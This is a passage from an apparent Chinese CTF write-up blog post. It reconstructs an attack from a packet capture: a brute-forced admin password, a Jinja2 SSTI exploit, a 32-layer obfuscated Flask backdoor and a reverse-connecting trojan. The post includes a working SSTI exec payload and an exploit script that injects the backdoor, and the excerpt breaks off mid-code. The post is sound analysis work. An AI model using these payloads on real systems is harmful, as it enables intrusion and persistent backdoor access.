@@ -1,0 +1,649 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>SnakeBackdoor-1：从流量包到木马外联的完整复盘 | 星萤</title><meta name="author" content="xingying"><meta name="copyright" content="xingying"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="从 7.8 MB 出口流量包出发，还原后台口令爆破、Jinja2 SSTI 打点、32 层混淆的 404 后门，并逆出一枚使用自定义 SM4 的木马，给出外联地址、通信密钥与落地位置。">
+<meta property="og:type" content="article">
+<meta property="og:title" content="SnakeBackdoor-1：从流量包到木马外联的完整复盘">
+<meta property="og:url" content="https://xingying-z.github.io/2026/12/08/snakebackdoor-1/index.html">
+<meta property="og:site_name" content="星萤">
+<meta property="og:description" content="从 7.8 MB 出口流量包出发，还原后台口令爆破、Jinja2 SSTI 打点、32 层混淆的 404 后门，并逆出一枚使用自定义 SM4 的木马，给出外联地址、通信密钥与落地位置。">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://xingying-z.github.io/img/snakebackdoor-1/cover.png">
+<meta property="article:published_time" content="2026-12-08T15:30:00.000Z">
+<meta property="article:modified_time" content="2026-12-08T15:30:00.000Z">
+<meta property="article:author" content="xingying">
+<meta property="article:tag" content="CTF">
+<meta property="article:tag" content="应急响应">
+<meta property="article:tag" content="流量分析">
+<meta property="article:tag" content="长城杯">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://xingying-z.github.io/img/snakebackdoor-1/cover.png"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "SnakeBackdoor-1：从流量包到木马外联的完整复盘",
+  "url": "https://xingying-z.github.io/2026/12/08/snakebackdoor-1/",
+  "image": "https://xingying-z.github.io/img/snakebackdoor-1/cover.png",
+  "datePublished": "2026-12-08T15:30:00.000Z",
+  "dateModified": "2026-12-08T15:30:00.000Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "xingying",
+      "url": "https://xingying-z.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.svg"><link rel="canonical" href="https://xingying-z.github.io/2026/12/08/snakebackdoor-1/index.html"><link rel="preconnect"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.0"><link rel="stylesheet" href="/pluginsSrc/@fortawesome/fontawesome-free/css/all.min.css?v=7.3.1"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        const data = { value }
+
+        if (ttl != null) {
+          data.expiry = Date.now() + ttl * 86400000
+        }
+
+        localStorage.setItem(key, JSON.stringify(data))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          const mediaQueryDark = window.matchMedia('(prefers-color-scheme: dark)')
+          const mediaQueryLight = window.matchMedia('(prefers-color-scheme: light)')
+
+          if (theme === undefined) {
+            if (mediaQueryLight.matches) activateLightMode()
+            else if (mediaQueryDark.matches) activateDarkMode()
+            else {
+              const hour = new Date().getHours()
+              const start = 6
+              const end = 18
+              const isNight =
+                start < end
+                    ? hour < start || hour >= end
+                    : hour >= start || hour < end
+              isNight ? activateDarkMode() : activateLightMode()
+            }
+            mediaQueryDark.addEventListener('change', e => {
+              if (saveToLocal.get('theme') === undefined) {
+                e.matches ? activateDarkMode() : activateLightMode()
+              }
+            })
+          } else {
+            theme === 'light' ? activateLightMode() : activateDarkMode()
+          }
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.xml","preload":false,"top_n_per_article":1,"unescape":false,"pagination":{"enable":false,"hitsPerPage":8},"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":true},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: '/pluginsSrc/@egjs/infinitegrid/dist/infinitegrid.min.js?v=4.13.0',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: true
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'SnakeBackdoor-1：从流量包到木马外联的完整复盘',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><style> #page-header { background: transparent !important; background-image: none !important; } #page-header::before, #page-header::after { background: transparent !important; display: none !important; } #web_bg { background: url('/img/bg.jpg') no-repeat fixed center / cover !important; } #body-wrap, #content-inner, #page, #recent-posts, #aside-content { background: transparent !important; } #recent-posts > .recent-post-item, #aside-content > .card-widget { background: rgba(255, 255, 255, 0.1) !important; backdrop-filter: blur(15px) !important; -webkit-backdrop-filter: blur(15px) !important; border-radius: 15px !important; border: 1px solid rgba(255, 255, 255, 0.2) !important; box-shadow: 0 4px 15px rgba(0,0,0,0.2) !important; } </style><meta name="generator" content="Hexo 8.1.2"><link rel="alternate" href="/atom.xml" title="星萤" type="application/atom+xml">
+</head><body><div id="loading-box"><div class="loading-left-bg"></div><div class="loading-right-bg"></div><div class="spinner-box"><div class="configure-border-1"><div class="configure-core"></div></div><div class="configure-border-2"><div class="configure-core"></div></div><div class="loading-word">加载中...</div></div></div><script>(()=>{
+  const $loadingBox = document.getElementById('loading-box')
+  const $body = document.body
+  const preloader = {
+    endLoading: () => {
+      if ($loadingBox.classList.contains('loaded')) return
+      $body.style.overflow = ''
+      $loadingBox.classList.add('loaded')
+    },
+    initLoading: () => {
+      $body.style.overflow = 'hidden'
+      $loadingBox.classList.remove('loaded')
+    }
+  }
+
+  preloader.initLoading()
+
+  if (document.readyState === 'complete') {
+    preloader.endLoading()
+  } else {
+    window.addEventListener('load', preloader.endLoading)
+    document.addEventListener('DOMContentLoaded', preloader.endLoading)
+    // Add timeout protection: force end after 7 seconds
+    setTimeout(preloader.endLoading, 7000)
+  }
+
+  if (false) {
+    btf.addGlobalFn('pjaxSend', preloader.initLoading, 'preloader_init')
+    btf.addGlobalFn('pjaxComplete', preloader.endLoading, 'preloader_end')
+  }
+})()</script><div class="bg-animation" id="web_bg" style="background-image: url(/url(/img/bg.jpg));"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/avatar.svg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">6</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">14</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">4</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg fixed" id="page-header" style="background-image: url(/img/snakebackdoor-1/cover.png);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">星萤</span></a><a class="nav-page-title" href="/"><span class="site-name">SnakeBackdoor-1：从流量包到木马外联的完整复盘</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">SnakeBackdoor-1：从流量包到木马外联的完整复盘</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-12-08T15:30:00.000Z" title="发表于 2026-12-08 23:30:00">2026-12-08</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-08T15:30:00.000Z" title="更新于 2026-12-08 23:30:00">2026-12-08</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/CTF/">CTF</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><p>公司网络出口出现异常通信，手上只有一个 7.8 MB 的 <code>attack.pcap</code>。题目要求从流量里找出漏洞攻击会话、写 exp 或重放、定位服务器上安装的后门木马，并分析它的外联地址、通信密钥和启动项位置。</p>
+<p>这篇复盘把五问全部走完，包括最后一枚<strong>用自研 SM4 变体加密</strong>的 ELF 木马——它的报错文案写着 “AES&#x2F;ECB”，但那是诱饵。</p>
+<p><img src="/img/snakebackdoor-1/attack-chain.png" alt="攻击链路"></p>
+<span id="more"></span>
+
+<h2 id="一、结论速览"><a href="#一、结论速览" class="headerlink" title="一、结论速览"></a>一、结论速览</h2><table>
+<thead>
+<tr>
+<th>#</th>
+<th>问题</th>
+<th>结论</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td>爆破成功的后台口令</td>
+<td><code>admin : zxcv*****123</code>（<code>flag&#123;zxcv*****123&#125;</code>）</td>
+</tr>
+<tr>
+<td>2</td>
+<td>漏洞攻击会话 &#x2F; exp</td>
+<td><code>POST /admin/preview</code> 的 Jinja2 SSTI，最终通过 <code>__builtins__[&#39;exec&#39;]</code> 注入后门</td>
+</tr>
+<tr>
+<td>3</td>
+<td>后门木马</td>
+<td><code>shell.zip</code>（ZipCrypto 密码 <code>nf2jd092jd01</code>）→ ELF64 反向连接木马，落地为 <code>/tmp/python3.13</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td>外联地址 &#x2F; 通信密钥</td>
+<td><code>192.168.1.201:58782</code>；SM4 密钥 <code>ac46fb610b313b4f32fc642d8834b456</code>（由握手 seed <code>0x34952046</code> 经 glibc <code>rand()</code> 派生）</td>
+</tr>
+<tr>
+<td>5</td>
+<td>启动项位置</td>
+<td><code>/tmp/python3.13</code>（root 直接执行；样本本身<strong>不含</strong>任何持久化代码，详见第七节）</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>文中口令与服务器上的 flag 均按博客惯例打码，中间段用 <code>*</code> 代替；文末给出还原方法。</p>
+</blockquote>
+<h2 id="二、现场与文件指纹"><a href="#二、现场与文件指纹" class="headerlink" title="二、现场与文件指纹"></a>二、现场与文件指纹</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">文件      attack.pcap</span><br><span class="line">大小      7,795,907 B</span><br><span class="line">帧数      32,060</span><br><span class="line">链路层    Ethernet</span><br><span class="line">时间窗    2025-12-21 13:04:02.818 → 13:11:18.337（435.5 s）</span><br><span class="line">SHA-256   52b64b4fdfa3bbadb41ad8ac0fc0cfe3a8d4c6480b5a87a372236eca9ca47f4e</span><br></pre></td></tr></table></figure>
+
+<p>协议分布很干净：<code>http 3607</code> 帧、<code>tls 2308</code>、<code>ssh 2515</code>，另有 <code>urlencoded-form 149</code> 帧——这 149 个表单就是后台登录请求，也是整条链的起点。</p>
+<p>三个关键主机：</p>
+<table>
+<thead>
+<tr>
+<th>角色</th>
+<th>地址</th>
+<th>依据</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>受害者</td>
+<td><code>192.168.1.200:5000</code></td>
+<td>Flask 站点「KKKK企业官网」，后台 <code>/admin/login</code></td>
+</tr>
+<tr>
+<td>攻击者</td>
+<td><code>192.168.1.111</code></td>
+<td>发起扫描、爆破、SSTI，并连接 C2 的 22 端口</td>
+</tr>
+<tr>
+<td>C2</td>
+<td><code>192.168.1.201</code></td>
+<td>木马反向连接目标，同时托管 <code>shell.zip</code></td>
+</tr>
+</tbody></table>
+<h2 id="三、第-1-问：爆破成功的后台口令"><a href="#三、第-1-问：爆破成功的后台口令" class="headerlink" title="三、第 1 问：爆破成功的后台口令"></a>三、第 1 问：爆破成功的后台口令</h2><h3 id="3-1-先把「成功」的判据定下来"><a href="#3-1-先把「成功」的判据定下来" class="headerlink" title="3.1 先把「成功」的判据定下来"></a>3.1 先把「成功」的判据定下来</h3><p>爆破题最容易翻车的地方是判据。这里不要靠页面文字，靠<strong>状态码</strong>：</p>
+<ul>
+<li>失败 → <code>200</code>，页面里带 <code>flash-danger 用户名或密码错误</code></li>
+<li>成功 → <code>302</code>，<code>Location: /admin/panel</code></li>
+</ul>
+<p>一条命令把 139 次请求和响应码拉平：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">tshark -r attack.pcap -Y <span class="string">&#x27;http.request.method==&quot;POST&quot; &amp;&amp; http.request.uri contains &quot;login&quot;&#x27;</span> \</span><br><span class="line">       -T fields -e frame.number -e tcp.stream -e http.file_data</span><br><span class="line">tshark -r attack.pcap -Y <span class="string">&#x27;http.response.code==302&#x27;</span> \</span><br><span class="line">       -T fields -e frame.number -e tcp.stream -e http.location</span><br></pre></td></tr></table></figure>
+
+<p>统计结果：<strong>139 次 POST、133 个不同口令</strong>，其中只有 2 次返回 302——而且是同一个口令提交了两次（第一次成功后重试了一次）：</p>
+<table>
+<thead>
+<tr>
+<th>帧号</th>
+<th>tcp.stream</th>
+<th>提交内容</th>
+<th>响应</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>27966</td>
+<td>1740</td>
+<td><code>username=admin&amp;password=zxcv*****123</code></td>
+<td>302 → <code>/admin/panel</code></td>
+</tr>
+<tr>
+<td>28397</td>
+<td>1764</td>
+<td><code>username=admin&amp;password=zxcv*****123</code></td>
+<td>302 → <code>/admin/panel</code></td>
+</tr>
+</tbody></table>
+<p>其余 137 次全是 200。</p>
+<p><img src="/img/snakebackdoor-1/brute-force.png" alt="爆破结果分布"></p>
+<h3 id="3-2-字典长什么样"><a href="#3-2-字典长什么样" class="headerlink" title="3.2 字典长什么样"></a>3.2 字典长什么样</h3><p>口令长度分布 <code>6:38 / 7:24 / 8:37 / 9:16 / 10:16 / 11:4 / 12:2</code>，内容是典型的「中文习惯弱口令 + 键盘序」组合：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">123456  a123456.  123456abc.  abc123456.  woaini1314  woaini520</span><br><span class="line">Huawei12#$  Admin@9000  1qazxsw21qaz  qq1314520  wang123  zxcv*****123</span><br></pre></td></tr></table></figure>
+
+<p><code>zxcvbnm</code> 这种键盘斜线序列本身就是高频弱口令，后面补 <code>123</code> 是常见变体——这也是为什么它排在字典尾部才被撞上（第 121 次尝试）。</p>
+<h3 id="3-3-验证"><a href="#3-3-验证" class="headerlink" title="3.3 验证"></a>3.3 验证</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 抓包里唯一一条 302</span></span><br><span class="line">tshark -r attack.pcap -Y <span class="string">&#x27;frame.number==28402&#x27;</span> -T fields -e http.response.code -e http.location</span><br><span class="line"><span class="comment"># 302  /admin/panel</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 登录后的管理面板（frame 28418）里明确写着「登录成功 / 已登录为管理员」</span></span><br><span class="line">tshark -r attack.pcap -Y <span class="string">&#x27;frame.number==28418&#x27;</span> -T fields -e http.file_data | xxd -r -p</span><br></pre></td></tr></table></figure>
+
+<p><strong>第 1 问答案：<code>flag&#123;zxcv*****123&#125;</code></strong></p>
+<h2 id="四、第-2-问：漏洞会话与-exp"><a href="#四、第-2-问：漏洞会话与-exp" class="headerlink" title="四、第 2 问：漏洞会话与 exp"></a>四、第 2 问：漏洞会话与 exp</h2><h3 id="4-1-后台面板暴露了一个模板渲染点"><a href="#4-1-后台面板暴露了一个模板渲染点" class="headerlink" title="4.1 后台面板暴露了一个模板渲染点"></a>4.1 后台面板暴露了一个模板渲染点</h3><p>登录后拿到的 <code>/admin/panel</code> 页面里，除了「新增公告」，还有一个「公告预览」表单：</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">h2</span>&gt;</span>公告预览<span class="tag">&lt;/<span class="name">h2</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">p</span>&gt;</span>在下面输入模板内容，服务器会直接渲染<span class="tag">&lt;/<span class="name">p</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">form</span> <span class="attr">method</span>=<span class="string">&quot;post&quot;</span> <span class="attr">action</span>=<span class="string">&quot;/admin/preview&quot;</span>&gt;</span></span><br><span class="line">  <span class="tag">&lt;<span class="name">textarea</span> <span class="attr">name</span>=<span class="string">&quot;preview_content&quot;</span> <span class="attr">rows</span>=<span class="string">&quot;6&quot;</span> <span class="attr">cols</span>=<span class="string">&quot;80&quot;</span>&gt;</span>Hello, world<span class="tag">&lt;/<span class="name">textarea</span>&gt;</span></span><br><span class="line">  ...</span><br></pre></td></tr></table></figure>
+
+<p>「服务器会直接渲染」——Jinja2 SSTI 的经典入口。</p>
+<h3 id="4-2-攻击者的三步探测"><a href="#4-2-攻击者的三步探测" class="headerlink" title="4.2 攻击者的三步探测"></a>4.2 攻击者的三步探测</h3><table>
+<thead>
+<tr>
+<th>帧号</th>
+<th>请求体</th>
+<th>意图</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>28546</td>
+<td><code>preview_content=&#123;&#123;7*7&#125;&#125;</code></td>
+<td>确认表达式求值（回显 49）</td>
+</tr>
+<tr>
+<td>28820</td>
+<td><code>preview_content=&#123;&#123; config &#125;&#125;</code></td>
+<td>确认 Flask 上下文可读</td>
+</tr>
+<tr>
+<td>29180</td>
+<td><code>preview_content=&#123;&#123;url_for.__globals__[&#39;__builtins__&#39;][&#39;exec&#39;](&quot;...&quot;)&#125;&#125;</code></td>
+<td>直接拿 <code>exec</code> 执行任意 Python</td>
+</tr>
+</tbody></table>
+<p>第三条是 4602 字节的载荷，结构是「SSTI 外壳 + base64 编码的 Python 加载器」：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">&#123;&#123;url_for.__globals__[<span class="string">&#x27;__builtins__&#x27;</span>][<span class="string">&#x27;exec&#x27;</span>](</span><br><span class="line">    <span class="string">&quot;import base64; exec(base64.b64decode(&#x27;&lt;B64&gt;&#x27;))&quot;</span>,</span><br><span class="line">    &#123;<span class="string">&#x27;request&#x27;</span>: url_for.__globals__[<span class="string">&#x27;request&#x27;</span>],</span><br><span class="line">     <span class="string">&#x27;app&#x27;</span>: get_flashed_messages.__globals__[<span class="string">&#x27;current_app&#x27;</span>]&#125;</span><br><span class="line">)&#125;&#125;</span><br></pre></td></tr></table></figure>
+
+<p>注意第二个参数：它把 <code>request</code> 和 <code>app</code> 显式塞进 <code>exec</code> 的 globals，因为后门代码要用到这两个对象。</p>
+<h3 id="4-3-exp"><a href="#4-3-exp" class="headerlink" title="4.3 exp"></a>4.3 exp</h3><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># exp_ssti.py —— 复现攻击者的打点过程</span></span><br><span class="line"><span class="keyword">import</span> re, requests</span><br><span class="line"></span><br><span class="line">BASE = <span class="string">&quot;http://192.168.1.200:5000&quot;</span></span><br><span class="line">PASS = <span class="string">&quot;zxcv&quot;</span> + <span class="string">&quot;*****&quot;</span> + <span class="string">&quot;123&quot;</span>      <span class="comment"># 第 1 问得到的管理员口令</span></span><br><span class="line"></span><br><span class="line">s = requests.Session()</span><br><span class="line">r = s.post(<span class="string">f&quot;<span class="subst">&#123;BASE&#125;</span>/admin/login&quot;</span>, data=&#123;<span class="string">&quot;username&quot;</span>: <span class="string">&quot;admin&quot;</span>, <span class="string">&quot;password&quot;</span>: PASS&#125;,</span><br><span class="line">           allow_redirects=<span class="literal">False</span>)</span><br><span class="line"><span class="keyword">assert</span> r.status_code == <span class="number">302</span>, <span class="string">&quot;登录失败，检查口令或靶机状态&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 1) 探测</span></span><br><span class="line"><span class="built_in">print</span>(s.post(<span class="string">f&quot;<span class="subst">&#123;BASE&#125;</span>/admin/preview&quot;</span>, data=&#123;<span class="string">&quot;preview_content&quot;</span>: <span class="string">&quot;&#123;&#123;7*7&#125;&#125;&quot;</span>&#125;).text)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 2) 注入：把后门注册成 404 处理器</span></span><br><span class="line">payload = <span class="built_in">open</span>(<span class="string">&quot;backdoor.py&quot;</span>).read()</span><br><span class="line">body = <span class="string">&quot;&#123;&#123;url_for.__globals__[&#x27;__builtins__&#x27;][&#x27;exec&#x27;](%r)&#125;&quot;</span> % payload</span><br><span class="line"><span class="built_in">print</span>(s.post(<span class="string">f&quot;<span class="subst">&#123;BASE&#125;</span>/admin/preview&quot;</span>, data=&#123;<span class="string">&quot;preview_content&quot;</span>: body&#125;).text[:<span class="number">200</span>])</span><br><span class="line"></span><br><span class="line"><span class="comment"># 3) 验证后门：任意一个不存在的路径都会触发</span></span><br><span class="line">r = s.post(<span class="string">f&quot;<span class="subst">&#123;BASE&#125;</span>/no-such-page&quot;</span>,</span><br><span class="line">           headers=&#123;<span class="string">&quot;X-Token-Auth&quot;</span>: <span class="string">&quot;3011aa21232beb7504432bfa90d32779&quot;</span>&#125;,</span><br><span class="line">           data=&#123;<span class="string">&quot;data&quot;</span>: rc4_hex(<span class="string">&quot;id&quot;</span>)&#125;)</span><br><span class="line"><span class="built_in">print</span>(r.text)</span><br></pre></td></tr></table></figure>
+
+<h2 id="五、第-3-问：32-层壳与-404-后门"><a href="#五、第-3-问：32-层壳与-404-后门" class="headerlink" title="五、第 3 问：32 层壳与 404 后门"></a>五、第 3 问：32 层壳与 404 后门</h2><h3 id="5-1-解混淆"><a href="#5-1-解混淆" class="headerlink" title="5.1 解混淆"></a>5.1 解混淆</h3><p>载荷最外层是一个标准的 Python 混淆器外壳：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">_ = <span class="keyword">lambda</span> __ : <span class="built_in">__import__</span>(<span class="string">&#x27;zlib&#x27;</span>).decompress(<span class="built_in">__import__</span>(<span class="string">&#x27;base64&#x27;</span>).b64decode(__[::-<span class="number">1</span>]))</span><br><span class="line"><span class="built_in">exec</span>((_)(<span class="string">b&#x27;==gf/jHnB8/...&#x27;</span>))     <span class="comment"># 字符串是「倒序的 base64」</span></span><br></pre></td></tr></table></figure>
+
+<p>关键在于它<strong>套了 32 层</strong>：每一层解压出来的内容，又是一条同样结构的 <code>exec((_)(b&#39;...&#39;))</code>，长度每次固定减少 76~80 字节。</p>
+<p><img src="/img/snakebackdoor-1/layers.png" alt="解混淆体积曲线"></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># unpack.py —— 一直剥到出现非壳代码为止</span></span><br><span class="line"><span class="keyword">import</span> base64, binascii, re, urllib.parse, zlib</span><br><span class="line"></span><br><span class="line">body = urllib.parse.unquote(</span><br><span class="line">    binascii.unhexlify(<span class="built_in">open</span>(<span class="string">&#x27;payload.hex&#x27;</span>).read().strip()).decode(<span class="string">&#x27;utf-8&#x27;</span>, <span class="string">&#x27;replace&#x27;</span>))</span><br><span class="line">m = re.search(<span class="string">r&quot;b64decode\(&#x27;([A-Za-z0-9+/=]+)&#x27;\)&quot;</span>, body, re.S)</span><br><span class="line">cur = base64.b64decode(m.group(<span class="number">1</span>)).decode(<span class="string">&#x27;utf-8&#x27;</span>, <span class="string">&#x27;replace&#x27;</span>)</span><br><span class="line"></span><br><span class="line">layer = <span class="number">0</span></span><br><span class="line"><span class="keyword">while</span> <span class="string">&quot;_)(b&#x27;&quot;</span> <span class="keyword">in</span> cur:                      <span class="comment"># 壳的特征：exec((_)(b&#x27;...&#x27;))</span></span><br><span class="line">    layer += <span class="number">1</span></span><br><span class="line">    s = cur.index(<span class="string">&quot;_)(b&#x27;&quot;</span>) + <span 